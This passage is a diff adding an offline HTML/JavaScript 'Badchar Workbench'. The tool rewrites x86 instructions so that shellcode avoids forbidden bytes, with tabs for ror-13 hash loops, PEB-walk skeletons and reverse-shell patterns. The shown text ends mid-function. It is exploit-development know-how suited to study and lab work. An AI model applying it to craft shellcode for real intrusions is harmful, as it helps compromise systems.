@@ -1,0 +1,1279 @@
+<meta name="claude:viewport-fit-sides" content="cover">
+<title>Badchar Workbench</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500;700&display=swap">
+<style>
+/* Layout: one column, debugger-listing panels with hex-offset eyebrows; the badchar set is a
+   persistent header band because every tool below reads from it. */
+:root{
+  --bg:#f2f4f5;
+  --surface:#ffffff;
+  --surface-2:#e9edef;
+  --fg:#12181c;
+  --muted:#5b6872;
+  --line:#d4dbdf;
+  --accent:#9a5600;
+  --accent-soft:#f6e6d0;
+  --bad:#a81e13;
+  --bad-soft:#f7dedb;
+  --ok:#0a6a56;
+  --ok-soft:#d7eee7;
+  --font-ui:"Inter",system-ui,-apple-system,"Segoe UI",sans-serif;
+  --font-mono:"JetBrains Mono",ui-monospace,"SF Mono",Menlo,Consolas,monospace;
+}
+@media (prefers-color-scheme:dark){
+  :root:not([data-theme="light"]){
+    --bg:#0e1316;
+    --surface:#161d21;
+    --surface-2:#1d262b;
+    --fg:#e2e9ec;
+    --muted:#8a99a3;
+    --line:#2a353b;
+    --accent:#e8a33d;
+    --accent-soft:#3a2a12;
+    --bad:#f08077;
+    --bad-soft:#3d1f1c;
+    --ok:#56c7a8;
+    --ok-soft:#133029;
+    color-scheme:dark;
+  }
+}
+:root[data-theme="dark"]{
+  --bg:#0e1316;
+  --surface:#161d21;
+  --surface-2:#1d262b;
+  --fg:#e2e9ec;
+  --muted:#8a99a3;
+  --line:#2a353b;
+  --accent:#e8a33d;
+  --accent-soft:#3a2a12;
+  --bad:#f08077;
+  --bad-soft:#3d1f1c;
+  --ok:#56c7a8;
+  --ok-soft:#133029;
+  color-scheme:dark;
+}
+
+*{box-sizing:border-box}
+body{
+  background:var(--bg);
+  color:var(--fg);
+  font-family:var(--font-ui);
+  font-size:15px;
+  line-height:1.55;
+  margin:0;
+}
+.wrap{
+  max-width:1040px;
+  margin:0 auto;
+  padding-left:max(16px,env(safe-area-inset-left,0px));
+  padding-right:max(16px,env(safe-area-inset-right,0px));
+  padding-block:0 56px;
+}
+
+/* ---------- masthead ---------- */
+header.mast{padding-block:34px 20px;border-bottom:1px solid var(--line)}
+h1{
+  font-family:var(--font-mono);
+  font-weight:700;
+  font-size:clamp(26px,5vw,36px);
+  letter-spacing:-0.02em;
+  margin:0 0 6px;
+  text-wrap:balance;
+}
+.tagline{color:var(--muted);margin:0;max-width:62ch}
+.rules{
+  margin-top:14px;
+  font-size:13px;
+  color:var(--muted);
+  border-left:2px solid var(--accent);
+  padding-left:12px;
+}
+.rules strong{color:var(--fg);font-weight:600}
+
+/* ---------- badchar band ---------- */
+.band{
+  background:var(--surface);
+  border:1px solid var(--line);
+  border-radius:4px;
+  margin-top:22px;
+  padding:16px;
+}
+.band-head{display:flex;flex-wrap:wrap;gap:10px;align-items:baseline;justify-content:space-between;margin-bottom:12px}
+.eyebrow{
+  font-family:var(--font-mono);
+  font-size:11px;
+  letter-spacing:0.14em;
+  text-transform:uppercase;
+  color:var(--muted);
+}
+.row{display:flex;flex-wrap:wrap;gap:8px;align-items:center}
+input[type=text]{
+  font-family:var(--font-mono);
+  font-size:14px;
+  background:var(--bg);
+  color:var(--fg);
+  border:1px solid var(--line);
+  border-radius:3px;
+  padding:8px 10px;
+  min-width:0;
+  flex:1 1 240px;
+}
+input[type=text]:focus-visible,select:focus-visible,button:focus-visible{
+  outline:2px solid var(--accent);
+  outline-offset:1px;
+}
+select{
+  font-family:var(--font-mono);
+  font-size:14px;
+  background:var(--bg);
+  color:var(--fg);
+  border:1px solid var(--line);
+  border-radius:3px;
+  padding:8px 10px;
+}
+button{
+  font-family:var(--font-ui);
+  font-size:13px;
+  font-weight:500;
+  background:var(--surface-2);
+  color:var(--fg);
+  border:1px solid var(--line);
+  border-radius:3px;
+  padding:8px 12px;
+  cursor:pointer;
+}
+button:hover{border-color:var(--accent)}
+button.preset{font-family:var(--font-mono);font-size:12px;padding:5px 8px}
+
+.grid256{
+  display:grid;
+  grid-template-columns:repeat(16,minmax(0,1fr));
+  gap:2px;
+  margin-top:14px;
+}
+.cell{
+  font-family:var(--font-mono);
+  font-size:10px;
+  text-align:center;
+  padding:3px 0;
+  border-radius:2px;
+  background:var(--surface-2);
+  color:var(--muted);
+  cursor:pointer;
+  user-select:none;
+  border:1px solid transparent;
+}
+.cell.bad{background:var(--bad-soft);color:var(--bad);border-color:var(--bad);font-weight:700}
+.count{font-family:var(--font-mono);font-size:12px;color:var(--muted)}
+
+/* ---------- tabs ---------- */
+nav.tabs{
+  display:flex;
+  gap:2px;
+  margin-top:26px;
+  overflow-x:auto;
+  border-bottom:1px solid var(--line);
+  scrollbar-width:thin;
+}
+nav.tabs button{
+  background:none;
+  border:none;
+  border-bottom:2px solid transparent;
+  border-radius:0;
+  padding:9px 13px;
+  white-space:nowrap;
+  color:var(--muted);
+  font-size:14px;
+}
+nav.tabs button[aria-selected=true]{color:var(--fg);border-bottom-color:var(--accent);font-weight:600}
+
+section.panel{padding-block:22px 0}
+h2{font-family:var(--font-mono);font-size:17px;font-weight:700;margin:0 0 4px;letter-spacing:-0.01em}
+.lede{color:var(--muted);font-size:14px;margin:0 0 16px;max-width:70ch}
+.field{display:flex;flex-direction:column;gap:4px;min-width:0}
+.field label{font-size:12px;color:var(--muted);font-family:var(--font-mono);letter-spacing:0.04em}
+.controls{display:flex;flex-wrap:wrap;gap:12px;align-items:flex-end;margin-bottom:18px}
+.controls .field{flex:0 1 220px}
+.field > input[type=text]{flex:0 0 auto;width:100%}
+
+/* ---------- results ---------- */
+.result{
+  background:var(--surface);
+  border:1px solid var(--line);
+  border-radius:4px;
+  margin-bottom:12px;
+  overflow:hidden;
+}
+.result-head{
+  display:flex;
+  flex-wrap:wrap;
+  gap:8px;
+  align-items:baseline;
+  justify-content:space-between;
+  padding:9px 13px;
+  background:var(--surface-2);
+  border-bottom:1px solid var(--line);
+}
+.result-title{font-family:var(--font-mono);font-size:13px;font-weight:700}
+.meta{font-family:var(--font-mono);font-size:11px;color:var(--muted)}
+.tag{
+  font-family:var(--font-mono);
+  font-size:10px;
+  letter-spacing:0.08em;
+  text-transform:uppercase;
+  padding:2px 6px;
+  border-radius:2px;
+  background:var(--ok-soft);
+  color:var(--ok);
+  font-weight:700;
+}
+.tag.warn{background:var(--accent-soft);color:var(--accent)}
+.tag.bad{background:var(--bad-soft);color:var(--bad)}
+table.listing{width:100%;border-collapse:collapse;font-family:var(--font-mono);font-size:13px}
+table.listing td{padding:5px 13px;vertical-align:top;border-top:1px solid var(--line)}
+table.listing tr:first-child td{border-top:none}
+td.bytes{color:var(--muted);white-space:nowrap;width:1%;font-variant-numeric:tabular-nums}
+td.asm{white-space:pre}
+td.note{color:var(--muted);font-family:var(--font-ui);font-size:12px;text-align:right}
+.scroller{overflow-x:auto}
+.pyhead{display:flex;flex-wrap:wrap;gap:8px;justify-content:space-between;align-items:center;padding:7px 13px;border-top:1px solid var(--line);background:var(--surface-2)}
+.pyhead span{font-family:var(--font-mono);font-size:10px;letter-spacing:0.14em;text-transform:uppercase;color:var(--muted)}
+.copybtn{font-size:11px;padding:3px 8px}
+pre.py{font-family:var(--font-mono);font-size:12px;line-height:1.6;margin:0;padding:11px 13px;overflow-x:auto;background:var(--bg);white-space:pre}
+pre.py .warnline{display:inline-block;width:100%;background:var(--bad-soft);color:var(--bad);font-weight:500}
+b.hot{color:var(--bad);font-weight:700}
+
+.empty{
+  border:1px dashed var(--line);
+  border-radius:4px;
+  padding:22px;
+  color:var(--muted);
+  font-size:14px;
+}
+
+/* ---------- hexdump ---------- */
+pre.dump{
+  font-family:var(--font-mono);
+  font-size:12.5px;
+  line-height:1.7;
+  background:var(--surface);
+  border:1px solid var(--line);
+  border-radius:4px;
+  padding:13px;
+  margin:0;
+  overflow-x:auto;
+}
+pre.dump .off{color:var(--muted)}
+pre.dump .hit{background:var(--bad-soft);color:var(--bad);font-weight:700;border-radius:2px}
+
+/* ---------- cookbook ---------- */
+.recipe{
+  background:var(--surface);
+  border:1px solid var(--line);
+  border-left:2px solid var(--accent);
+  border-radius:3px;
+  padding:13px 15px;
+  margin-bottom:12px;
+}
+.recipe h3{font-family:var(--font-mono);font-size:13.5px;margin:0 0 3px;font-weight:700}
+.recipe p{margin:0 0 9px;font-size:13.5px;color:var(--muted)}
+.recipe pre{
+  font-family:var(--font-mono);
+  font-size:12.5px;
+  background:var(--bg);
+  border:1px solid var(--line);
+  border-radius:3px;
+  padding:9px 11px;
+  margin:0;
+  overflow-x:auto;
+  line-height:1.65;
+}
+.recipe pre .c{color:var(--muted)}
+.recipe pre .x{color:var(--bad);text-decoration:line-through}
+
+footer{margin-top:40px;padding-top:18px;border-top:1px solid var(--line);color:var(--muted);font-size:13px}
+footer code{font-family:var(--font-mono);font-size:12.5px}
+</style>
+
+<div class="wrap">
+
+<header class="mast">
+  <h1>Badchar Workbench</h1>
+  <p class="tagline">Rewrites for x86 instructions whose encoding contains a byte you can't send. Every suggestion is shown with the exact bytes it assembles to, checked against your set.</p>
+  <p class="rules"><strong>Offline and advisory.</strong> No network calls, no model, nothing generated at runtime. Uses a fixed encoding tables and arithmetic you can verify by hand. It proposes; you assemble and test.</p>
+</header>
+
+<div class="band">
+  <div class="band-head">
+    <span class="eyebrow">Badchar set</span>
+    <span class="count" id="badCount"></span>
+  </div>
+  <div class="row">
+    <input type="text" id="badInput" spellcheck="false" aria-label="Bad characters">
+    <button id="applyBad">Apply</button>
+  </div>
+  <div class="row" style="margin-top:8px">
+    <button class="preset" data-set="00">\x00</button>
+    <button class="preset" data-set="00 0a 0d">\x00\x0a\x0d</button>
+    <button class="preset" data-set="00 09 0a 0b 0c 0d 20">whitespace + null</button>
+    <button class="preset" data-set="00 0a 0d 25 26 2b 3d">URL-encoded</button>
+    <button class="preset" data-set="">none</button>
+  </div>
+  <div class="grid256" id="grid" role="group" aria-label="Byte map, click to toggle"></div>
+</div>
+
+<nav class="tabs" role="tablist">
+  <button role="tab" data-tab="imm" aria-selected="true">Immediate</button>
+  <button role="tab" data-tab="mem" aria-selected="false">Displacement</button>
+  <button role="tab" data-tab="rot" aria-selected="false">Shift / rotate</button>
+  <button role="tab" data-tab="jmp" aria-selected="false">Short jump</button>
+  <button role="tab" data-tab="scan" aria-selected="false">Scan bytes</button>
+  <button role="tab" data-tab="skel" aria-selected="false">Skeleton</button>
+  <button role="tab" data-tab="book" aria-selected="false">Cookbook</button>
+</nav>
+
+<!-- ============ IMMEDIATE ============ -->
+<section class="panel" id="tab-imm">
+  <h2>Get a value into a register</h2>
+  <p class="lede">The usual: a hashed function name, a port, a pointer, a string fragment. Enter the value you need and the register you want it in.</p>
+  <div class="controls">
+    <div class="field">
+      <label for="immVal">value (hex)</label>
+      <input type="text" id="immVal" spellcheck="false" value="0xadf509d9">
+    </div>
+    <div class="field">
+      <label for="immReg">register</label>
+      <select id="immReg">
+        <option>eax</option><option>ecx</option><option>edx</option><option>ebx</option>
+        <option>esi</option><option>edi</option><option>ebp</option>
+      </select>
+    </div>
+    <div class="field">
+      <label for="immMode">ends with</label>
+      <select id="immMode">
+        <option value="reg">value in register</option>
+        <option value="push">value pushed on stack</option>
+      </select>
+    </div>
+  </div>
+  <div id="immOut"></div>
+</section>
+
+<!-- ============ DISPLACEMENT ============ -->
+<section class="panel" id="tab-mem" hidden>
+  <h2>Dereference with a dirty displacement</h2>
+  <p class="lede">PEB and export-table walks live on offsets like <code>0x0c</code>, <code>0x1c</code> and <code>0x20</code>. When the displacement byte is in your set, compute the address instead of encoding it.</p>
+  <div class="controls">
+    <div class="field">
+      <label for="memDst">destination</label>
+      <select id="memDst"><option>eax</option><option>ecx</option><option>edx</option><option>ebx</option><option selected>edi</option><option>esi</option></select>
+    </div>
+    <div class="field">
+      <label for="memSrc">base</label>
+      <select id="memSrc"><option>eax</option><option>ecx</option><option>edx</option><option>ebx</option><option selected>esi</option><option>edi</option><option>ebp</option></select>
+    </div>
+    <div class="field">
+      <label for="memDisp">displacement</label>
+      <input type="text" id="memDisp" spellcheck="false" value="0x0c">
+    </div>
+  </div>
+  <div id="memOut"></div>
+</section>
+
+<!-- ============ ROTATE ============ -->
+<section class="panel" id="tab-rot" hidden>
+  <h2>Shift or rotate by a dirty count</h2>
+  <p class="lede">The ror-13 hash loop is the classic: <code>0x0d</code> is a bad byte almost everywhere. A rotate splits cleanly because two rotations compose.</p>
+  <div class="controls">
+    <div class="field">
+      <label for="rotOp">op</label>
+      <select id="rotOp"><option>ror</option><option>rol</option><option>shl</option><option>shr</option><option>sar</option></select>
+    </div>
+    <div class="field">
+      <label for="rotReg">register</label>
+      <select id="rotReg"><option>eax</option><option>ecx</option><option selected>edx</option><option>ebx</option><option>esi</option><option>edi</option></select>
+    </div>
+    <div class="field">
+      <label for="rotN">count</label>
+      <input type="text" id="rotN" spellcheck="false" value="0x0d">
+    </div>
+  </div>
+  <div id="rotOut"></div>
+</section>
+
+<!-- ============ JUMP ============ -->
+<section class="panel" id="tab-jmp" hidden>
+  <h2>Short jump with a dirty displacement</h2>
+  <p class="lede">A conditional short jump is two bytes: opcode and a signed distance. You can't rewrite the distance — you change it, by padding the block the jump skips over.</p>
+  <div class="controls">
+    <div class="field">
+      <label for="jmpOp">instruction</label>
+      <select id="jmpOp">
+        <option value="74">jz / je</option>
+        <option value="75">jnz / jne</option>
+        <option value="eb">jmp short</option>
+        <option value="7c">jl</option>
+        <option value="7d">jge</option>
+        <option value="7e">jle</option>
+        <option value="7f">jg</option>
+        <option value="e3">jecxz</option>
+      </select>
+    </div>
+    <div class="field">
+      <label for="jmpD">current distance</label>
+      <input type="text" id="jmpD" spellcheck="false" value="0x09">
+    </div>
+  </div>
+  <div id="jmpOut"></div>
+</section>
+
+<!-- ============ SCAN ============ -->
+<section class="panel" id="tab-scan" hidden>
+  <h2>Scan assembled bytes</h2>
+  <p class="lede">Paste what your assembler produced, in any of <code>\x90\x90</code>, <code>90 90</code> or <code>0x90,0x90</code>. Offsets are listed so you can match them against a per-instruction assembly pass.</p>
+  <div class="field" style="margin-bottom:14px">
+    <label for="scanIn">shellcode</label>
+    <input type="text" id="scanIn" spellcheck="false" value="\xc1\xca\x0d\x01\xc2\x8b\x76\x1c\x8b\x5e\x08">
+  </div>
+  <div id="scanOut"></div>
+</section>
+
+<!-- ============ SKELETON ============ -->
+<section class="panel" id="tab-skel" hidden>
+  <h2>PEB-walk skeleton</h2>
+  <p class="lede">The find_kernel32 / find_function / resolve-symbols scaffold, as a complete script. Every line is assembled and checked against your set, and the ones that will produce a blocked byte are marked in place. The rewrites are yours to choose from the other tabs — this only tells you where to look.</p>
+  <div id="skelSummary"></div>
+  <div class="result">
+    <div class="result-head">
+      <span class="result-title">shellcode.py</span>
+      <span class="meta" id="skelMeta"></span>
+    </div>
+    <div class="pyhead"><span>complete script</span><button class="copybtn">Copy as Python</button></div>
+    <pre class="py" id="skelPy"></pre>
+  </div>
+</section>
+
+<!-- ============ COOKBOOK ============ -->
+<section class="panel" id="tab-book" hidden>
+  <h2>Patterns worth knowing by heart</h2>
+  <p class="lede">The handful of rewrites that cover most of a custom reverse shell. Struck-through lines are the version that produces the bad byte.</p>
+  <div id="bookOut"></div>
+</section>
+
+<footer>
+  <p><strong>Pair this with per-instruction attribution.</strong> Assembling the whole block at once gives you a byte offset and nothing else. Assemble line by line for a second pass and you get the source line that produced each bad byte:</p>
+  <pre class="dump" style="margin-top:10px"><span class="off">ks = Ks(KS_ARCH_X86, KS_MODE_32)
+off = 0
+for line in [l.strip() for l in CODE.split(";") if l.strip()]:
+    enc, _ = ks.asm(line)
+    b = bytes(enc)
+    hits = [off + i for i, c in enumerate(b) if c in BADCHARS]
+    if hits:
+        print("%-36s %s   <- %s" % (line, b.hex(), hits))
+    off += len(b)</span></pre>
+  <p style="margin-top:10px">Labels and relative jumps won't assemble in isolation, so keep the whole-block assembly for the real output and use the per-line pass only to find the culprit. A bad byte in a jump displacement belongs to no single line — that one goes to the Short jump tab.</p>
+</footer>
+
+</div>
+
+<script>
+"use strict";
+
+/* ------------------------------------------------------------------ */
+/* badchar set                                                         */
+/* ------------------------------------------------------------------ */
+const bad = new Set();
+
+function parseBytes(s){
+  const out = [];
+  const re = /(?:0x|\\x)?([0-9a-fA-F]{2})/g;
+  let m;
+  while ((m = re.exec(s)) !== null) out.push(parseInt(m[1], 16));
+  return out;
+}
+function setBad(list){
+  bad.clear();
+  list.forEach(b => bad.add(b));
+  renderGrid();
+  refresh();
+}
+function badString(){
+  return [...bad].sort((a,b)=>a-b).map(b=>"\\x"+hx2(b)).join("");
+}
+
+function hx2(b){ return b.toString(16).padStart(2,"0"); }
+function hx8(v){ return "0x"+(v>>>0).toString(16).padStart(8,"0"); }
+function hxs(v){ v=v>>>0; return "0x"+v.toString(16); }
+
+const grid = document.getElementById("grid");
+function renderGrid(){
+  if (!grid.childElementCount){
+    for (let i=0;i<256;i++){
+      const d = document.createElement("div");
+      d.className = "cell";
+      d.textContent = hx2(i);
+      d.dataset.b = i;
+      d.title = "toggle 0x"+hx2(i);
+      d.addEventListener("click", () => {
+        const n = +d.dataset.b;
+        if (bad.has(n)) bad.delete(n); else bad.add(n);
+        renderGrid();
+        document.getElementById("badInput").value = badString();
+        refresh();
+      });
+      grid.appendChild(d);
+    }
+  }
+  [...grid.children].forEach(d => {
+    d.classList.toggle("bad", bad.has(+d.dataset.b));
+  });
+  document.getElementById("badCount").textContent =
+    bad.size + " of 256 unusable  ·  " + (256 - bad.size) + " clean";
+}
+
+/* ------------------------------------------------------------------ */
+/* x86 encoders — register-direct forms only, matching what an          */
+/* assembler picks (short imm8 form when the immediate fits)            */
+/* ------------------------------------------------------------------ */
+const REGS = ["eax","ecx","edx","ebx","esp","ebp","esi","edi"];
+const rn = r => REGS.indexOf(r);
+const U  = v => v >>> 0;
+const dw = v => { v=U(v); return [v&255,(v>>>8)&255,(v>>>16)&255,(v>>>24)&255]; };
+const fitsI8 = v => { v=U(v); return v <= 0x7f || v >= 0xffffff80; };
+
+function ins(asm, bytes){ return {asm, bytes}; }
+
+const movImm  = (r,v) => ins(`mov ${REGS[r]}, ${hx8(v)}`, [0xb8+r, ...dw(v)]);
+const pushReg = r      => ins(`push ${REGS[r]}`, [0x50+r]);
+const popReg  = r      => ins(`pop ${REGS[r]}`,  [0x58+r]);
+const incReg  = r      => ins(`inc ${REGS[r]}`,  [0x40+r]);
+const decReg  = r      => ins(`dec ${REGS[r]}`,  [0x48+r]);
+const negReg  = r      => ins(`neg ${REGS[r]}`,  [0xf7, 0xd8+r]);
+const notReg  = r      => ins(`not ${REGS[r]}`,  [0xf7, 0xd0+r]);
+const xorSelf = r      => ins(`xor ${REGS[r]}, ${REGS[r]}`, [0x31, 0xc0+(r<<3)+r]);
+
+const REG8 = ["al","cl","dl","bl","ah","ch","dh","bh"];
+const movR8  = (i,v) => ins(`mov ${REG8[i]}, ${hxs(v&0xff)}`, [0xb0+i, v&255]);
+const movR16 = (r,v) => ins(`mov ${REGS[r].slice(1)}, ${hxs(v&0xffff)}`,
+                            [0x66, 0xb8+r, v&255, (v>>>8)&255]);
+function rrOp(op, dst, src){
+  const opc = {add:0x01, sub:0x29, xor:0x31, and:0x21, or:0x09}[op];
+  return ins(`${op} ${REGS[dst]}, ${REGS[src]}`, [opc, 0xc0+(src<<3)+dst]);
+}
+
+const ARITH = {add:0, or:1, and:4, sub:5, xor:6, cmp:7};
+const ACC   = {add:0x05, or:0x0d, and:0x25, sub:0x2d, xor:0x35};
+
+function arith(op, r, v){
+  const d = ARITH[op];
+  if (fitsI8(v)) return ins(`${op} ${REGS[r]}, ${hxs(U(v)&0xff)}`, [0x83, 0xc0+(d<<3)+r, U(v)&255]);
+  if (r === 0)   return ins(`${op} eax, ${hx8(v)}`, [ACC[op], ...dw(v)]);
+  return ins(`${op} ${REGS[r]}, ${hx8(v)}`, [0x81, 0xc0+(d<<3)+r, ...dw(v)]);
+}
+function arithAl(op, v){           // 8-bit accumulator form, low byte only
+  const opc = {add:0x04, sub:0x2c, xor:0x34, and:0x24, or:0x0c}[op];
+  return ins(`${op} al, ${hxs(v&0xff)}`, [opc, v&255]);
+}
+function pushImm(v){
+  if (fitsI8(v)) return ins(`push ${hxs(U(v)&0xff)}`, [0x6a, U(v)&255]);
+  return ins(`push ${hx8(v)}`, [0x68, ...dw(v)]);
+}
+// mov dst, [base + disp]
+function movMem(dst, base, disp){
+  disp = disp|0;
+  const bytes = [0x8b];
+  let mod;
+  if (disp === 0 && base !== 5) mod = 0;
+  else if (disp >= -128 && disp <= 127) mod = 1;
+  else mod = 2;
+  bytes.push((mod<<6) + (dst<<3) + base);
+  if (base === 4) bytes.push(0x24);                 // SIB for esp
+  if (mod === 1) bytes.push(disp & 255);
+  if (mod === 2) bytes.push(...dw(disp));
+  const d = disp === 0 ? "" : (disp > 0 ? "+"+hxs(disp) : "-"+hxs(-disp));
+  return ins(`mov ${REGS[dst]}, [${REGS[base]}${d}]`, bytes);
+}
+const SHIFT = {rol:0, ror:1, shl:4, shr:5, sar:7};
+function shiftImm(op, r, n){
+  if (n === 1) return ins(`${op} ${REGS[r]}, 1`, [0xd1, 0xc0+(SHIFT[op]<<3)+r]);
+  return ins(`${op} ${REGS[r]}, ${hxs(n)}`, [0xc1, 0xc0+(SHIFT[op]<<3)+r, n & 255]);
+}
+
+/* ------------------------------------------------------------------ */
+/* cleanliness                                                         */
+/* ------------------------------------------------------------------ */
+const okByte = b => !bad.has(b);
+const okIns  = i => i.bytes.every(okByte);
+const okSeq  = s => s.every(okIns);
+const seqLen = s => s.reduce((n,i)=>n+i.bytes.length, 0);
+
+function dirtyBytes(seq){
+  const out = [];
+  seq.forEach(i => i.bytes.forEach(b => { if (bad.has(b) && !out.includes(b)) out.push(b); }));
+  return out;
+}
+
+/* ------------------------------------------------------------------ */
+/* rendering                                                           */
+/* ------------------------------------------------------------------ */
+function bytesHtml(i){
+  return i.bytes.map(b => bad.has(b)
+    ? '<b class="hot">'+hx2(b)+'</b>'
+    : hx2(b)).join(" ");
+}
+// one line of a keystone CODE tuple, in the layout the source file already uses
+function pyLine(i){
+  const mn   = i.asm.split(/\s+/)[0];
+  const rest = i.asm.slice(mn.length).trim();
+  const text = "   " + mn.padEnd(6) + rest;
+  return '    "' + text.padEnd(35) + ';"  #   ' + i.bytes.map(hx2).join(" ");
+}
+
+function card(title, seq, note, state){
+  const total = seqLen(seq);
+  const tagCls = state === "ok" ? "" : state === "warn" ? " warn" : " bad";
+  const tagTxt = state === "ok" ? "clean" : state === "warn" ? "check" : "blocked";
+  const rows = seq.map(i =>
+    `<tr><td class="bytes">${bytesHtml(i)}</td><td class="asm">${esc(i.asm)}</td></tr>`).join("");
+  return `<div class="result">
+    <div class="result-head">
+      <span class="result-title">${esc(title)}</span>
+      <span class="meta"><span class="tag${tagCls}">${tagTxt}</span> &nbsp;${total} byte${total===1?"":"s"} · ${seq.length} instruction${seq.length===1?"":"s"}</span>
+    </div>
+    <div class="scroller"><table class="listing">${rows}</table></div>
+    ${note ? `<table class="listing"><tr><td class="note" colspan="2">${note}</td></tr></table>` : ""}
+    <div class="pyhead"><span>paste into CODE</span><button class="copybtn">Copy as Python</button></div>
+    <pre class="py">${esc(seq.map(pyLine).join("\n"))}</pre>
+  </div>`;
+}
+function esc(s){
+  return String(s).replace(/[&<>]/g, c => ({"&":"&amp;","<":"&lt;",">":"&gt;"}[c]));
+}
+function emptyMsg(t){ return `<div class="empty">${esc(t)}</div>`; }
+
+/* ------------------------------------------------------------------ */
+/* IMMEDIATE builder                                                   */
+/* ------------------------------------------------------------------ */
+function buildImmediate(value, r, wantPush){
+  const out = [];
+  const tail = wantPush ? [pushReg(r)] : [];
+
+  const add = (title, seq, note) => {
+    if (!okSeq(seq)) return;
+    out.push({title, seq, note, len: seqLen(seq)});
+  };
+
+  // direct
+  if (wantPush){
+    const direct = [pushImm(value)];
+    if (okSeq(direct)) out.push({title:"push it directly", seq:direct, note:"", len:seqLen(direct)});
+  }
+  add("load it directly", [movImm(r, value), ...tail], "");
+
+  if (U(value) === 0) add("zero the register", [xorSelf(r), ...tail], "");
+
+  // zero first, then load only the part that is non-zero
+  if (U(value) !== 0 && U(value) <= 0xffff)
+    add("zero, then load the low half", [xorSelf(r), movR16(r, value), ...tail],
+        "the operand-size prefix keeps the immediate to two bytes");
+  if (U(value) !== 0 && U(value) <= 0xff && r <= 3)
+    add("zero, then load the low byte", [xorSelf(r), movR8(r, value), ...tail], "");
+
+  // neg / not
+  add("negate", [movImm(r, U(-value)), negReg(r), ...tail],
+      `<code>${hx8(U(-value))}</code> negates to <code>${hx8(value)}</code>`);
+  add("complement", [movImm(r, U(~value)), notReg(r), ...tail],
+      `one's complement of <code>${hx8(value)}</code>`);
+
+  // per-byte xor mask — independent per byte, so it almost always exists
+  let mask = 0, maskOk = true;
+  for (let i=0;i<4;i++){
+    const x = (U(value) >>> (i*8)) & 255;
+    let k = -1;
+    for (let c=0;c<256;c++) if (okByte(c) && okByte(x ^ c)) { k = c; break; }
+    if (k < 0) { maskOk = false; break; }
+    mask = U(mask | (k << (i*8)));
+  }
+  if (maskOk && mask !== 0){
+    add("xor mask", [movImm(r, U(value ^ mask)), arith("xor", r, mask), ...tail],
+        `each byte masked on its own — <code>${hx8(U(value^mask))} ^ ${hx8(mask)}</code>`);
+  }
+
+  // additive deltas, imm8 forms first
+  const deltaHits = [];
+  for (let d=1; d<0x30000 && deltaHits.length<6; d++){
+    const a = [movImm(r, U(value + d)), arith("sub", r, d), ...tail];
+    if (okSeq(a)) { deltaHits.push({title:"add a delta, subtract it back", seq:a,
+      note:`assemble <code>${hx8(U(value+d))}</code>, then take <code>${hxs(d)}</code> off`}); continue; }
+    const b = [movImm(r, U(value - d)), arith("add", r, d), ...tail];
+    if (okSeq(b)) deltaHits.push({title:"subtract a delta, add it back", seq:b,
+      note:`assemble <code>${hx8(U(value-d))}</code>, then add <code>${hxs(d)}</code>`});
+  }
+  deltaHits.slice(0,3).forEach(h => out.push({...h, len:seqLen(h.seq)}));
+
+  // low-byte-only fix (eax): no borrow, so the upper three bytes are untouched
+  if (r === 0){
+    const lo = U(value) & 255;
+    for (let d=1; d<=lo; d++){
+      const seq = [movImm(0, U(value - d)), arithAl("add", d), ...tail];
+      if (okSeq(seq)){
+        out.push({title:"patch the low byte only", seq,
+          note:`<code>add al</code> cannot carry here because the low byte is <code>${hx2(lo)}</code>`,
+          len:seqLen(seq)});
+        break;
+      }
+    }
+  }
+
+  // inc / dec runs for tiny corrections
+  for (let d=1; d<=4; d++){
+    for (const [dir, f, word] of [[+1, incReg, "inc"], [-1, decReg, "dec"]]){
+      const base = U(value - dir*d);
+      const seq = [movImm(r, base), ...Array.from({length:d}, ()=>f(r)), ...tail];
+      if (okSeq(seq)){
+        out.push({title:`${word} ${d===1?"once":d+" times"}`, seq,
+          note:`from <code>${hx8(base)}</code>`, len:seqLen(seq)});
+        d = 99; break;
+      }
+    }
+    if (d === 99) break;
+  }
+
+  // hold the correction in a second register, so its own immediate stays small
+  const pool = [1,2,3,0].filter(s => s !== r);
+  let found = 0;
+  outer:
+  for (const s of pool){
+    for (let sh=0; sh<=24; sh+=8){
+      for (let k=1; k<=255; k++){
+        const D = U(k << sh);
+        for (const [op, base] of [["add", U(value - D)], ["sub", U(value + D)], ["xor", U(value ^ D)]]){
+          const load = movImm(r, base);
+          if (!okIns(load)) continue;
+          const consts = buildConst(s, D);
+          if (!consts.length) continue;
+          const seq = [load, ...consts[0], rrOp(op, r, s), ...tail];
+          if (okSeq(seq)){
+            out.push({title:`hold ${hxs(D)} in ${REGS[s]}`, seq,
+              note:`<code>${hx8(base)}</code>, then ${op} <code>${hxs(D)}</code>`,
+              len:seqLen(seq)});
+            if (++found >= 2) break outer;
+          }
+        }
+      }
+    }
+  }
+
+  out.sort((a,b) => a.len - b.len || a.seq.length - b.seq.length);
+  return out;
+}
+
+// sequences that leave the constant D in register s (s must be eax..ebx for the 8-bit halves)
+function buildConst(s, D){
+  const outs = [];
+  if (D >= 1 && D <= 0xff)                       outs.push([xorSelf(s), movR8(s, D)]);
+  if (D >= 0x100 && D <= 0xff00 && !(D & 0xff))  outs.push([xorSelf(s), movR8(s+4, D>>>8)]);
+  if (D >= 1 && D <= 0xffff)                     outs.push([xorSelf(s), movR16(s, D)]);
+  for (const sh of [8,16,24]){
+    const k = D / (1 << sh);
+    if (Number.isInteger(k) && k >= 1 && k <= 0xff)
+      outs.push([xorSelf(s), movR8(s, k), shiftImm("shl", s, sh)]);
+  }
+  outs.push([movImm(s, D)]);
+  return outs.filter(okSeq);
+}
+
+function refreshImm(){
+  const el = document.getElementById("immOut");
+  const raw = document.getElementById("immVal").value.trim();
+  const v = parseInt(raw.replace(/^0x/i,""), 16);
+  if (!Number.isFinite(v)){ el.innerHTML = emptyMsg("Enter a hex value, e.g. 0xadf509d9."); return; }
+  const r = rn(document.getElementById("immReg").value);
+  const wantPush = document.getElementById("immMode").value === "push";
+
+  const naive = wantPush ? [pushImm(v)] : [movImm(r, v)];
+  let html = card("what you wrote", naive, "", okSeq(naive) ? "ok" : "bad");
+  if (okSeq(naive)){
+    html += emptyMsg("Nothing to work around — this encodes clean as it stands.");
+    el.innerHTML = html;
+    return;
+  }
+  html += `<p class="lede" style="margin-top:18px">Blocked by ${dirtyBytes(naive).map(b=>"<code>0x"+hx2(b)+"</code>").join(", ")}. Alternatives, shortest first:</p>`;
+  const opts = buildImmediate(v, r, wantPush);
+  if (!opts.length){
